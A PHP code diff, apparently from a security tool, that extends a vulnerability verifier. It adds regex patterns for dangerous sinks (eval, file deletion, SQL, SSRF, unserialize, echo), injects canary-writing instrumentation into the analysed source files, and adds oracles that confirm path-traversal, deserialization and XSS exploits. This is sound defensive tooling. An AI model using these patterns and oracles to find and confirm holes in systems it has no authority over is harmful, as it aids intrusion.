             'TaintedCallable' => '/(?:call_user_func(?:_array)?\s*\(|new\s+\$|->\s*\$[A-Za-z_])/i',
+            'TaintedEval' => '/\b(?:eval|assert|create_function)\s*\(/i',
             'TaintedInclude' => '/\b(?:include|include_once|require|require_once)\b/i',
             'TaintedSSRF' => '/(?:curl_(?:init|setopt)|file_get_contents|fsockopen|stream_socket_client'
                 . '|->(?:get|post|request|sendRequest))\s*\(/i',
+            'TaintedFile' => '/\b(?:file_get_contents|file_put_contents|fopen|unlink|copy|file|link|mkdir'
+                . '|move_uploaded_file|readfile|rename|rmdir|symlink|touch|glob|scandir|opendir'
+                . '|highlight_file|show_source)\s*\(/i',
+            'TaintedSql' => '/(?:\b(?:mysqli_query|mysqli_real_query|mysqli_multi_query|pg_exec|pg_query'
+                . '|pg_send_query)\s*\(|->\s*(?:query|querySingle|exec|prepare|real_query|multi_query)\s*\()/i',
+            'TaintedNosql' => '/(?:->\s*(?:find|findOne|aggregate|update|delete)|\b(?:find|query|aggregate))\s*\(/i',
+            'TaintedHtml', 'TaintedHtmlAttribute', 'TaintedUrlScheme' => '/\b(?:echo|print)\b/i',
+            'TaintedUnserialize' => '/\b(?:unserialize|igbinary_unserialize)\s*\(/i',
             default => throw new RuntimeException('Unsupported sink instrumentation type: ' . $issueType),
         };
         $preferred = $line - 1;
@@ -918,6 +1543,17 @@ final class Verifier
         }
         $candidate = $lines[$index];
         $indent = substr($candidate, 0, strlen($candidate) - strlen(ltrim($candidate)));
+        $insertIndex = $index;
+        if ($issueType === 'TaintedNosql' && str_contains($candidate, 'function ')) {
+            foreach (array_slice($lines, $index, 6, true) as $lineIndex => $functionLine) {
+                if (!str_contains($functionLine, '{')) {
+                    continue;
+                }
+                $insertIndex = $lineIndex + 1;
+                $indent = substr($functionLine, 0, strlen($functionLine) - strlen(ltrim($functionLine))) . '    ';
+                break;
+            }
+        }
         $statement = $indent . '\\file_put_contents(' . self::phpString($marker) . ', '
             . self::phpString($nonce . "\n") . ', FILE_APPEND);' . "\n";
         if ($issueType === 'TaintedCallable') {
@@ -925,12 +1561,37 @@ final class Verifier
                 . $callableName . '(...$_psalmOnlineIgnored): void { \\file_put_contents('
                 . self::phpString($canary) . ', ' . self::phpString($nonce) . '); } }' . "\n"
                 . $statement;
+        } elseif ($issueType === 'TaintedUnserialize') {
+            $statement = $indent . 'if (!\\function_exists(' . self::phpString($callableName) . ')) { function '
+                . $callableName . '(string $_psalmOnlineClass): void { \\file_put_contents('
+                . self::phpString($canary) . ', ' . self::phpString('object:')
+                . ' . $_psalmOnlineClass); } }' . "\n"
+                . $indent . '\\ini_set(' . self::phpString('unserialize_callback_func') . ', '
+                . self::phpString($callableName) . ');' . "\n"
+                . $statement;
         }
-        if (self::startsInHtml($code, strlen(implode('', array_slice($lines, 0, $index))))) {
+        $after = null;
+        if ($issueType === 'TaintedUnserialize'
+            && preg_match(
+                '/^\s*(\$[A-Za-z_][A-Za-z0-9_]*)\s*=\s*(?:\\\\)?(?:igbinary_)?unserialize\s*\(/i',
+                $candidate,
+                $assignment,
+            ) === 1
+            && isset($assignment[1])
+        ) {
+            $value = $assignment[1];
+            $after = $indent . '\\file_put_contents(' . self::phpString($canary) . ', \\is_object(' . $value
+                . ') ? ' . self::phpString('object:') . ' . \\get_class(' . $value . ') : \\gettype(' . $value
+                . '));' . "\n";
+        }
+        if (self::startsInHtml($code, strlen(implode('', array_slice($lines, 0, $insertIndex))))) {
             // The closing tag swallows the newline after it, so the page prints nothing extra.
             $statement = '<?php ' . ltrim($statement, " \t") . '?>' . "\n";
         }
-        array_splice($lines, $index, 0, [$statement]);
+        array_splice($lines, $insertIndex, 0, [$statement]);
+        if ($after !== null) {
+            array_splice($lines, $insertIndex + 2, 0, [$after]);
+        }
         if (file_put_contents($file, implode('', $lines)) === false) {
             throw new RuntimeException('Could not instrument the reported sink');
         }
@@ -962,6 +1623,65 @@ final class Verifier
     {
         if (file_exists($file)) {
             unlink($file);
+        }
+    }
+
+    /** @param array<string, mixed> $input */
+    private function prepareOracle(
+        string $family,
+        array $input,
+        string $canary,
+        string $controlCanary,
+        string $nonce,
+    ): void {
+        self::unlinkIfExists($canary);
+        self::unlinkIfExists($controlCanary);
+        if ($family !== 'path-traversal') {
+            return;
+        }
+
+        $operation = self::fileOperation($input);
+        if (($operation === 'read' || $operation === 'delete')
+            && file_put_contents($canary, $nonce) === false
+        ) {
+            throw new RuntimeException('Could not create the filesystem attack oracle');
+        }
+        if ($operation === 'delete'
+            && file_put_contents($controlCanary, 'psalm-online-benign') === false
+        ) {
+            throw new RuntimeException('Could not create the filesystem control oracle');
+        }
+    }
+
+    /** @param array<string, mixed> $input */
+    private function prepareControlOracle(
+        string $family,
+        array $input,
+        string $canary,
+        string $controlCanary,
+        string $nonce,
+    ): void {
+        if ($family !== 'path-traversal') {
+            self::unlinkIfExists($canary);
+            self::unlinkIfExists($controlCanary);
+            return;
+        }
+
+        self::unlinkIfExists($canary);
+        self::unlinkIfExists($controlCanary);
+        $operation = self::fileOperation($input);
+        if ($operation === 'read') {
+            if (file_put_contents($controlCanary, 'psalm-online-benign') === false) {
+                throw new RuntimeException('Could not create the filesystem read control');
+            }
+            return;
+        }
+        if ($operation === 'delete') {
+            if (file_put_contents($canary, $nonce) === false
+                || file_put_contents($controlCanary, 'psalm-online-benign') === false
+            ) {
+                throw new RuntimeException('Could not reset the filesystem deletion control');
+            }
         }
     }
 
@@ -1061,12 +1781,16 @@ final class Verifier
         string $callbackLog,
         string $nonce,
         array $input,
+        string $response,
     ): array {
         if ($family === 'os-command-execution') {
             $identity = $this->awaitCommandIdentity($canary);
             return [$identity !== null, $identity];
         }
-        if ($family === 'code-execution' || $family === 'local-file-inclusion') {
+        if ($family === 'code-execution'
+            || $family === 'php-code-injection'
+            || $family === 'local-file-inclusion'
+        ) {
             $observed = $this->awaitContent($canary, $nonce);
             return [$observed, $observed ? $nonce : null];
         }
@@ -1075,7 +1799,46 @@ final class Verifier
             $observed = $this->awaitContent($callbackLog, '/' . $nonce);
             return [$observed, $observed ? $callback : null];
         }
+        if ($family === 'path-traversal') {
+            $operation = self::fileOperation($input);
+            if ($operation === 'read') {
+                $observed = str_contains($response, $nonce);
+                return [$observed, $observed ? $nonce : null];
+            }
+            if ($operation === 'write') {
+                $observed = $this->awaitFile($canary);
+                return [$observed, $observed ? 'attacker-selected filesystem path created' : null];
+            }
+            $observed = $this->awaitMissing($canary);
+            return [$observed, $observed ? 'attacker-selected filesystem path removed' : null];
+        }
+        if ($family === 'unsafe-deserialization') {
+            foreach (['object:stdClass', 'object:PsalmOnlineObject_' . $nonce] as $object) {
+                if ($this->awaitContent($canary, $object)) {
+                    return [true, $object];
+                }
+            }
+            return [false, null];
+        }
+        if ($family === 'cross-site-scripting') {
+            $callback = '/xss-' . $nonce;
+            $observed = $this->awaitContent($callbackLog, $callback);
+            return [$observed, $observed ? $callback : null];
+        }
         return [false, null];
+    }
+
+    private function awaitMissing(string $path): bool
+    {
+        $deadline = microtime(true) + 1.0;
+        do {
+            clearstatcache(true, $path);
+            if (!file_exists($path)) {
+                return true;
+            }
+            delay(0.025);
+        } while (microtime(true) < $deadline);
+        return false;
     }
 
     private function awaitGrowth(string $path, int $previousSize): bool
